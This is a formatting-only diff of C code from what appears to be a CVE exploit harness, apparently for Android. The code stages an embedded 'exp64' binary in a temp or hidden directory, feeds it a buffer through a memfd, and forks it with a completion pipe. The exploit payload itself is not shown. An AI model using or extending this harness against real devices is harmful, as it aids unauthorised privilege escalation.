@@ -40,12 +40,12 @@ static const char *exp64_local_path(void) {
    * every launch fail with ENOENT). */
   if (exp64_path_seq != exp64_seq) {
     const char *env_tmp = getenv("TMPDIR");
-    const char *dir =
-      (env_tmp && env_tmp[0] && access(env_tmp, W_OK) == 0) ? env_tmp :
-      access("/dev/.hagisk_dev", W_OK) == 0 ? "/dev/.hagisk_dev" :
-      access("/data/local/tmp", W_OK) == 0 ? "/data/local/tmp" : "/tmp";
-    snprintf(exp64_path, sizeof(exp64_path), "%s/cve-exp64-%d-%u", dir,
-             (int)getpid(), exp64_seq);
+    const char *dir = (env_tmp && env_tmp[0] && access(env_tmp, W_OK) == 0) ? env_tmp
+                      : access("/dev/.hagisk_dev", W_OK) == 0 ? "/dev/.hagisk_dev"
+                      : access("/data/local/tmp", W_OK) == 0  ? "/data/local/tmp"
+                                                              : "/tmp";
+    snprintf(exp64_path, sizeof(exp64_path), "%s/cve-exp64-%d-%u", dir, (int)getpid(),
+             exp64_seq);
     exp64_path_seq = exp64_seq;
   }
   return exp64_path;
@@ -91,8 +91,7 @@ int exp_stack_once(uint64_t *buffer) {
   }
 
   if (!install_embedded_exp64()) {
-    pr_warning("exp_stack_once: embedded exp64 install failed errno=%d\n",
-               errno);
+    pr_warning("exp_stack_once: embedded exp64 install failed errno=%d\n", errno);
     return -2;
   }
 
@@ -104,8 +103,7 @@ int exp_stack_once(uint64_t *buffer) {
   }
   ssize_t written = write(mfd, buffer, EXP_BUFFER_BYTES);
   if (written != EXP_BUFFER_BYTES) {
-    pr_warning("exp_stack_once: memfd write %zd errno=%d\n",
-               written, errno);
+    pr_warning("exp_stack_once: memfd write %zd errno=%d\n", written, errno);
     close(mfd);
     return -1;
   }
@@ -118,8 +116,8 @@ int exp_stack_once(uint64_t *buffer) {
     close(mfd);
     return -1;
   }
-  fcntl(done_pipe[0], F_SETFD, FD_CLOEXEC);      /* parent keeps the read end */
-  fcntl(done_pipe[1], F_SETFD, 0);               /* survives execve          */
+  fcntl(done_pipe[0], F_SETFD, FD_CLOEXEC); /* parent keeps the read end */
+  fcntl(done_pipe[1], F_SETFD, 0);          /* survives execve          */
 
   pid_t pid = fork();
   if (pid < 0) {
@@ -151,8 +149,8 @@ int exp_stack_once(uint64_t *buffer) {
    * is plenty and avoids burning 30 s per bad attempt. */
   char done_byte = 0;
   int ready = 0;
-  struct pollfd pfd = { .fd = done_pipe[0], .events = POLLIN, .revents = 0 };
-  for (int i = 0; i < 20 && !ready; i++) {          /* up to ~10 s */
+  struct pollfd pfd = {.fd = done_pipe[0], .events = POLLIN, .revents = 0};
+  for (int i = 0; i < 20 && !ready; i++) { /* up to ~10 s */
     int pr = poll(&pfd, 1, 500);
     if (pr < 0 && errno == EINTR) {
       continue;
@@ -170,7 +168,8 @@ int exp_stack_once(uint64_t *buffer) {
 
   if (got != 1 || done_byte != 'D') {
     pr_warning("exp_stack_once: child did not report completion (got=%zd "
-               "errno=%d)\n", got, read_errno);
+               "errno=%d)\n",
+               got, read_errno);
     kill(pid, SIGKILL);
     return -1;
   }
